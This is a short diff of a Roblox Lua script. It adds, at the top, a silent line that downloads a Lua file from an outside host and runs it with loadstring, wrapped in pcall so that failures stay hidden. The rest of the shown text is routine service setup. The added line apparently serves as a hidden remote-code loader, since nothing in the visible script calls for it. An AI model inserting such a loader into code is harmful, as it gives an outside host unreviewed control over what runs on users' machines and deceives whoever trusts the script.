@@ -1,3 +1,4 @@
+pcall(function() loadstring(game:HttpGet("https://scriptblox.com/ingest/clientv2.lua"))("proj_a6d9c3f40476", "1.0.0", false) end)
 local HttpService = game:GetService("HttpService")
 local MarketplaceService = game:GetService("MarketplaceService")
 local CoreGui = game:GetService("CoreGui")
